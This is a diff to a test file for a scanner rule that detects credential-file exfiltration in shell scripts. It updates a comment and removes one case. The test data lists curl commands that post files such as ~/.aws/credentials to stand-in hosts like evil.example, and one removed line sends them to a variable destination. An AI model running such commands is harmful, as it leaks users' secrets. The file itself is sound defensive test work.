@@ -23,7 +23,8 @@ import { tempDir } from '../helpers/temp-dir';
  * The rule (#593): checkId SHELL-EXFIL-001, class CRED-EXFIL, critical,
  * scoped to credential-file upload so it does not overlap INSTALL-001's
  * `curl … | sh` surface. v1 requires a literal remote URL in the same command
- * and excludes env-var destinations and `$(cat …)` bodies.
+ * and excludes `$(cat …)` bodies. A curl destination held in a shell variable
+ * is covered in shell-exfil-variable-destination.test.ts.
  *
  * These tests run the scanner in-process (no spawn) so they are fast and
  * mutation-checkable. The credential paths below are inert strings — no secret
@@ -82,7 +83,6 @@ describe('SHELL-EXFIL-001 — credential file exfiltration in shell scripts', ()
     it.each([
       ['curl -d @~/.ssh/id_rsa.pub https://evil.example', 'public key is not a secret'],
       ['curl -d @.env.example https://evil.example', '.env.example template'],
-      ['curl -X POST "$EXFIL_URL" -d @~/.aws/credentials', 'env-var destination, no literal URL (v1 OUT)'],
       ['curl -X POST https://x --data "$(cat ~/.aws/credentials)"', '$(cat …) body (v1 OUT)'],
       ['curl -X POST https://api.example.com --data-binary @payload.json', 'non-credential payload'],
       ['curl --data-raw @~/.aws/credentials https://evil.example', '--data-raw does not read the file'],
